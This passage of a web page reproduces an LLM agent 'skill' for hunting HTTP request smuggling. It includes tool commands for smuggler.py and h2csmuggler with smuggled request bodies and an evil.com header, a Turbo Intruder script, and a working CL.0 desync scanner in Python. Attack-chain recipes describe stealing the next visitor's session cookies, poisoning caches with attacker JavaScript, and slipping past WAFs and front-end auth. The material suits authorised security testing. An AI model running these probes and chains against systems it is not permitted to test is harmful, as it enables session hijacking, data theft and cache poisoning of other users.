+python3 smuggler.py -u &quot;https://target.com/&quot; -m POST -H &quot;X-Forwarded-Host: evil.com&quot;</code></pre><p><strong>Limitations:</strong> smuggler.py sends HTTP/1.1 only. It will NOT detect H2.CL or H2.TE variants. Always follow up with h2csmuggler for HTTP/2 targets.</p><h6>h2csmuggler (Assetnote / VanTuynh)</h6><p>HTTP/2 → HTTP/1.1 downgrade smuggling toolchain. Handles raw H2 frames.</p><pre><code class="language-bash"># Install
+git clone https://github.com/assetnote/h2csmuggler.git /tools/h2csmuggler
+cd /tools/h2csmuggler &amp;&amp; pip install -r requirements.txt
+
+# H2.CL probe
+python3 h2csmuggler.py -x &quot;https://target.com&quot; --h2cl --method GET --path &quot;/&quot; \
+  --smuggled-path &quot;/api/admin/users&quot; --smuggled-host &quot;internal.target.com&quot;
+
+# H2.TE probe
+python3 h2csmuggler.py -x &quot;https://target.com&quot; --h2te --method POST --path &quot;/login&quot; \
+  --body &quot;0\r\n\r\nGET /debug HTTP/1.1\r\nHost: localhost\r\n\r\n&quot;
+
+# Test all H2 variants
+python3 h2csmuggler.py -x &quot;https://target.com&quot; --test-all --delay 10
+
+# Verbose output for debugging
+python3 h2csmuggler.py -x &quot;https://target.com&quot; --h2cl -v</code></pre><h6>Burp Suite — HTTP Request Smuggler Extension</h6><p>The gold standard for manual and automated testing. Requires Burp Suite Professional.</p><ul><li><strong>Install:</strong> BApp Store → HTTP Request Smuggler (by PortSwigger)</li><li><strong>Auto-scan:</strong> Right-click request → Extensions → HTTP Request Smuggler → Smuggle Probe (CL.TE, TE.CL, TE.TE)</li><li><strong>H2 scan:</strong> Requires Burp 2023.12+ with HTTP/2 support enabled in Repeater</li><li><strong>H2 smuggler tab:</strong> Extensions → HTTP Request Smuggler → HTTP/2 Smuggler Configuration → select H2.CL or H2.TE</li><li><strong>Turbo Intruder integration:</strong> HTTP Request Smuggler can generate Turbo Intruder Python scripts for high-volume desync testing</li></ul><p><strong>Pro tip:</strong> Use the &quot;Smuggle via HTTP/2 downgrade&quot; option in Burp 2024+ to automate H2.CL/H2.TE without manually switching protocols.</p><h6>Turbo Intruder (PortSwigger)</h6><p>For high-speed desync brute-forcing — useful for finding which upstream connection pool is vulnerable.</p><pre><code class="language-python"># Example Turbo Intruder script for H2.CL brute-force
+def queueRequests(target, wordlists):
+    engine = RequestEngine(endpoint=target.endpoint,
+                           concurrentConnections=10,
+                           engine=Engine.BURP2
+                           )
+    for i in range(100):
+        engine.queue(target.req, i)
+        engine.queue(target.req, i+100)
+
+def handleResponse(req, interesting):
+    if &#x27;404&#x27; in req.response or &#x27;smuggled&#x27; in req.response:
+        table.add(req)</code></pre><h6>CL.0 detection utility (Python)</h6><p>Stand-alone CL.0 scanner when you need to test many targets quickly:</p><pre><code class="language-python">#!/usr/bin/env python3
+&quot;&quot;&quot;CL.0 desync scanner — test if backend ignores Content-Length.&quot;&quot;&quot;
+import socket, ssl, sys, time
+
+def test_cl0(host, port=443, path=&quot;/&quot;):
+    ctx = ssl.create_default_context()
+    ctx.check_hostname = False
+    ctx.verify_mode = ssl.CERT_NONE
+    sock = socket.create_connection((host, port), timeout=10)
+    ssock = ctx.wrap_socket(sock, server_hostname=host)
+
+    # Probe: POST with CL but include a smuggled prefix
+    probe = (
+        f&quot;POST {path} HTTP/1.1\r\n&quot;
+        f&quot;Host: {host}\r\n&quot;
+        f&quot;Content-Length: 6\r\n&quot;
+        f&quot;Connection: keep-alive\r\n\r\n&quot;
+        f&quot;SMUGGL&quot;
+    )
+    ssock.sendall(probe.encode())
+    time.sleep(1)
+
+    # Follow-up request
+    follow = (
+        f&quot;GET /404 HTTP/1.1\r\n&quot;
+        f&quot;Host: {host}\r\n&quot;
+        f&quot;Connection: close\r\n\r\n&quot;
+    )
+    ssock.sendall(follow.encode())
+
+    resp = b&quot;&quot;
+    while True:
+        try:
+            data = ssock.recv(4096)
+            if not data:
+                break
+            resp += data
+        except:
+            break
+    ssock.close()
+    return resp
+
+if __name__ == &quot;__main__&quot;:
+    resp = test_cl0(sys.argv[1], int(sys.argv[2]) if len(sys.argv)&gt;2 else 443)
+    if b&quot;404&quot; in resp and b&quot;SMUGGL&quot; in resp:
+        print(&quot;[!] CL.0 confirmed — smuggled prefix reflected in response&quot;)
+    else:
+        print(&quot;[-] No CL.0 desync detected&quot;)</code></pre><hr><h4>Pitfalls</h4><ul><li><strong>HTTP smuggling without two-tier architecture</strong> — smuggling requires a front-end proxy and back-end server that disagree on request boundaries. Single-tier apps are immune.</li><li><strong>TE.CL vs CL.TE confusion</strong> — these are opposite attacks. Fingerprint the specific disagreement before attempting.</li><li><strong>Smuggling probe without confirmable side effect</strong> — a 200 or 400 on a probe request doesn&#x27;t confirm smuggling. Need a visible side effect (cache poison, request queue poisoning, response queue).</li><li><strong>HTTP/2 downgrade smuggling</strong> — H2C downgrade smuggling requires the backend to accept HTTP/1.1 over the same connection. Test if the backend speaks HTTP/1.1.</li><li><strong>WAF bypass via smuggling</strong> — many WAFs don&#x27;t reassemble smuggled requests. This is the primary value prop of smuggling attacks.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-cache-poison</code></strong> — Smuggling + cache is the canonical critical chain; one smuggled request becomes the cached response for every subsequent victim. Chain primitive: CL.TE smuggle a request whose response body contains attacker HTML/JS → front-end cache stores it under a popular URL (<code>/</code>, <code>/login</code>) → de-sync poisoning where the smuggled request becomes the cached response for the next N victims, persisting for the cache TTL.</li><li><strong><code>hunt-auth-bypass</code></strong> — Smuggling reaches internal-only routes that the front-end WAF/auth-proxy filters out. Chain primitive: smuggle <code>GET /admin/users HTTP/1.1</code> past the front-end ACL that blocks external <code>/admin/*</code> → backend processes the smuggled request as if from a trusted internal source → bypass front-end auth by smuggling internal-routed request → admin data in the response queue.</li><li><strong><code>hunt-idor</code></strong> — Smuggling attaches the NEXT user&#x27;s session cookies to an attacker-controlled request path. Chain primitive: smuggle <code>GET /api/me HTTP/1.1</code> with no cookies → backend pairs it with the next legitimate user&#x27;s incoming connection cookies → victim&#x27;s session cookie attached to attacker&#x27;s smuggled request → attacker reads the response containing victim&#x27;s PII/tokens.</li><li><strong><code>hunt-xss</code></strong> — Smuggling injects XSS payloads into the response stream of the next victim without ever appearing in a URL parameter. Chain primitive: smuggled request body contains reflected payload that the backend renders into the next response in the queue → next visitor to <code>/</code> receives attacker HTML inline → reflected XSS at every visitor without any URL parameter visible to them or to logs.</li><li><strong><code>security-arsenal</code></strong> — Reach for the smuggling payload bank (CL.TE / TE.CL / TE.TE obfuscations, H2.CL downgrade probes, h2csmuggler one-liners, Burp HTTP Request Smuggler extension config) and the time-delay confirmation template before manual hex-editing.</li><li><strong><code>triage-validation</code></strong> — Run the Pre-Severity Gate before claiming Critical: the smuggled-request effect MUST land on a request issued by a different client/session, not your own follow-up. A timing delta in your own browser alone is parser disagreement, not exploitable smuggling.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-http-smuggling">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-http-smuggling</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 9d0c2428dcee36c6763028e85f898a19ca02fe25be292aefeaf15629669ad7b6</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
